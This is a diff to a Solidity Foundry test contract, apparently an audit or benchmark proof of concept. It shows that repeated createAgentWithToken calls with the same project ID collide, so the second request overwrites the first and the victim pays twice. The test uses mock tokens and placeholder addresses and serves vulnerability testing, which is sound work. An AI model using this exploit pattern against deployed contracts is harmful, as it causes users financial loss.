@@ -4,48 +4,71 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_205_L13_r1 is ExhibitHarness {
-    function _configure() private {
+    address private constant VICTIM = address(0xBEEF);
+    address private constant ATTACKER = address(0xCAFE);
+    uint256 private constant COST = 100e18;
+
+    string private constant BASE_PROPOSAL = "base64Proposal";
+    string private constant SERVER_URL_1 = "https://server-one.example";
+    string private constant SERVER_URL_2 = "https://server-two.example";
+
+    function _setupPayment() private {
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        blueprint.setCreateAgentTokenCost(address(mockToken), COST);
+
+        mockToken.mint(VICTIM, COST * 10);
+
+        vm.prank(VICTIM);
+        mockToken.approve(address(blueprint), type(uint256).max);
     }
 
     function exploit() internal override {
-        _impact("token_decimals", 18);
-        _impact("cond_specific_timing", 1);
-
-        address user = address(0xBEEF);
-        address attacker = address(0xCAFE);
-
-        _victim(user);
-        _attacker(attacker);
+        _victim(VICTIM);
+        _attacker(ATTACKER);
         _protocol(address(blueprint));
         _measureToken(address(mockToken));
 
-        _configure();
+        _impact("token_decimals", 18);
+        _impact("cond_specific_timing", 1);
 
-        mockToken.mint(user, 200e18);
-        vm.prank(user);
-        mockToken.approve(address(blueprint), type(uint256).max);
+        _setupPayment();
 
-        bytes32 pid = keccak256("duplicate-project");
-        string memory proposal = "base64-proposal";
-        string memory url1 = "https://server-one.example";
-        string memory url2 = "https://server-two.example";
+        uint256 balanceBefore = mockToken.balanceOf(VICTIM);
 
-        vm.startPrank(user);
-        bytes32 r1 = blueprint.createAgentWithToken(pid, proposal, address(0), url1, address(mockToken));
+        vm.prank(VICTIM);
+        bytes32 requestId1 = blueprint.createAgentWithToken(
+            projectId, BASE_PROPOSAL, address(0), SERVER_URL_1, address(mockToken)
+        );
 
-        bool secondOk;
-        try blueprint.createAgentWithToken(pid, proposal, address(0), url2, address(mockToken)) returns (bytes32 r2) {
-            secondOk = true;
-            r2;
+        bool secondSucceeded;
+        bytes32 requestId2;
+
+        vm.prank(VICTIM);
+        try blueprint.createAgentWithToken(
+            projectId, BASE_PROPOSAL, address(0), SERVER_URL_2, address(mockToken)
+        ) returns (bytes32 id) {
+            secondSucceeded = true;
+            requestId2 = id;
         } catch {
-            secondOk = false;
+            secondSucceeded = false;
         }
-        vm.stopPrank();
 
-        assertTrue(secondOk, "second duplicate request reverted; no overwrite/loss");
-        assertEq(mockToken.balanceOf(user), 0, "expected both maximum create-agent fees to be charged");
-        r1;
+        assertTrue(secondSucceeded, "second request reverted");
+        assertEq(requestId1, requestId2, "request IDs did not collide");
+
+        assertEq(
+            blueprint.getLatestDeploymentRequestID(VICTIM),
+            requestId2,
+            "latest getter did not return surviving request"
+        );
+
+        string memory proof = blueprint.getDeploymentProof(requestId1);
+        assertEq(bytes(proof).length, 0, "unexpected proof for overwritten request");
+
+        assertEq(
+            balanceBefore - mockToken.balanceOf(VICTIM),
+            COST * 2,
+            "victim did not pay for both requests"
+        );
     }
 }
